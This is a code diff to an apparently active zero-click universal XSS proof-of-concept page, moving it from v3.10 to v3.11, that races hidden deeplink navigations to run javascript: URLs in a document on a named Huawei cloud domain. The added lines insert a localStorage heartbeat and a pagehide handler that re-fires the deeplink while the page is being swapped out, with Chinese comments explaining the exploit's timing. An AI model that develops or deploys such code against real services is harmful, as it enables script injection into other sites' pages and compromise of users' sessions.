@@ -14,7 +14,7 @@ body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14p
 </style>
 </head>
 <body>
-<div id="ver">POC v3.10</div>
+<div id="ver">POC v3.11</div>
 <div id="tip">正在打开…</div>
 <!-- 隐藏锚点：deeplink载体（锚点导航被onOverrideUrlLoading拦截，页面本身不动） -->
 <a id="go" href="#" style="display:none"></a>
@@ -23,7 +23,7 @@ body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14p
 'use strict';
 
 /* =====================================================================
- * H-016 零click UXSS POC v3.10 —— 竞race目标 feeds-drcn.cloud.huawei.com.cn
+ * H-016 零click UXSS POC v3.11 —— 竞race目标 feeds-drcn.cloud.huawei.com.cn
  * WIN_PAYLOAD/RETRY_PAYLOAD与hub_feeds.html v3.10逐字节一致（改需同步）
  *
  * 【v3.10变更（v3.9二十八轮零WIN+设备leveldb直读遥测教训）】
@@ -215,7 +215,7 @@ function fireChain() {
     e.ts = e.ts || [];
     if (e.ts.length < 24) { e.ts.push(Date.now() - T0); }
     localStorage.setItem('p3eng', JSON.stringify(e));
-    if (tip) { tip.textContent = '引擎v3.10 fire#' + e.fires + '（此页消失前可见）'; }
+    if (tip) { tip.textContent = '引擎v3.11 fire#' + e.fires + '（此页消失前可见）'; }
   } catch (x) { }
   try { go.click(); } catch (e) { }
 }
@@ -228,6 +228,30 @@ for (var li = 0; li < LADDER.length; li++) {
     setTimeout(function () { rebuildHref(n); fireChain(); }, t);
   })(li + 1, LADDER[li]);
 }
+
+/* v3.11心跳：100ms写alive（15s封顶）——文档死亡(swap)时刻从leveldb
+ * 末值直读，闭合"swap何时发生"这个最大诊断盲区 */
+setInterval(function () {
+  try {
+    if (Date.now() - T0 > 15000) { return; }
+    var e = JSON.parse(localStorage.getItem('p3eng') || '{}');
+    e.alive = Date.now() - T0;
+    localStorage.setItem('p3eng', JSON.stringify(e));
+  } catch (x) { }
+}, 100);
+
+/* v3.11临终一搏：pagehide=swap正在发生——此刻补发锚点deeplink，native
+ * 解析(~10-30ms)落在swap后→loadUrl(javascript:)执行于campaign文档=
+ * 按构造的straddle（引擎若拒收dying doc的导航则无损）。同时写died
+ * 时刻与alive交叉验证swap时间 */
+window.addEventListener('pagehide', function () {
+  try {
+    var e = JSON.parse(localStorage.getItem('p3eng') || '{}');
+    e.died = Date.now() - T0;
+    localStorage.setItem('p3eng', JSON.stringify(e));
+  } catch (x) { }
+  try { go.click(); } catch (e) { }
+}, true);
 
 /* victim导航v3.10：700ms（v3.7唯一实测成功位形：请求先于风暴爬坡
  * 发出，响应被饿~2.3s→swap≈3s落节流循环覆盖期内。v3.8=102ms饿到
